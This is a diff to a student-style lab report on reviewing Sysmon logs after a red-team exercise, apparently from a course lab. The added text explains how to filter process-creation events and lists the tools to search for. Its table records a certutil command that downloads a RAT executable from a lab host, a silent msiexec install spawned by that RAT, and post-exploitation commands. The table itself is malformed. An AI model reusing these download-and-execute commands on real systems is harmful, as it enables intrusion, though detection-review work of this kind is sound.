@@ -399,13 +399,30 @@ dir C:\temp\sysmon.evtx
 * Commands executed for exfiltration and privilege escalation.
 
 #### Open Event Viewer via RDP:
-*
+* Action menu -> Open Saved Log, browse to **C:\temp\sysmon.evtx**, open it.
+* With that log selected, right-click it -> **Filter Current Log**, and in the Event IDs box type 1, then OK. Now you see only process-creation events.
+* Looks like:
+<img width="1473" height="886" alt="image" src="https://github.com/user-attachments/assets/836ac45d-8ccd-4aec-8930-dd37ac0c1c71" />
+* To find my activity, I used **Find** (or Ctrl+F) and search for each name one at a time: `rat1`, `certutil`, `enumerate`, `7z`, `net`, `msiexec`, `wmic`, `vssadmin`. Each hit shows the full event with Image, CommandLine, and ParentImage in the General tab, which is exactly what fills your table
+
+* Screenshots of my Activity:
+<img width="979" height="888" alt="image" src="https://github.com/user-attachments/assets/050aa158-8955-4fde-968b-d8742e6ae437" />
+
 
 3. Detection Review: For each identified execution, determine if it would be flagged by standard enterprise detection rules (e.g., Sigma rules). Note any executions that might have gone undetected and explain why.
 ### Documentation for Phase 5
 **Report Section:**
 
 1. Create a table listing each significant execution found in the Sysmon logs: Timestamp, Process Name, Parent Process, and Command Line Arguments.
+
+| # | Timestamp | Process Name - og filename | Parent Process - parent image | CMD Line Arguments |
+|---|---|---|---|---|
+| 1 | 6:21:52 AM | msiexec.exe | rat1.exe | msiexec.exe /quiet /package C:\Users\CHAMPU~1\AppData\Local\Temp\phnYIKIdYmi.msi | certutil -urlcache -f http://10.0.17.25:8000/rat1.exe C:\Users\champuser\Desktop\ratl.exe |
+| 2 | 6:14:25 AM| CertUtil.exe | cmd.exe | 
+| 3 | getprivs | Privileges the champuser token holds |
+| 4 | ipconfig | Network interfaces, the (target) `10.0.17.50` address, subnet, gateway |
+| 5 | ps | Running processes with PIDs and the account they run as |
+
 2. Provide an analysis of which executions were likely detected by standard security monitoring and which were not.
 3. Suggest one improvement to the detection logic or one change to your TTPs that would have reduced the likelihood of detection for a specific phase.
 
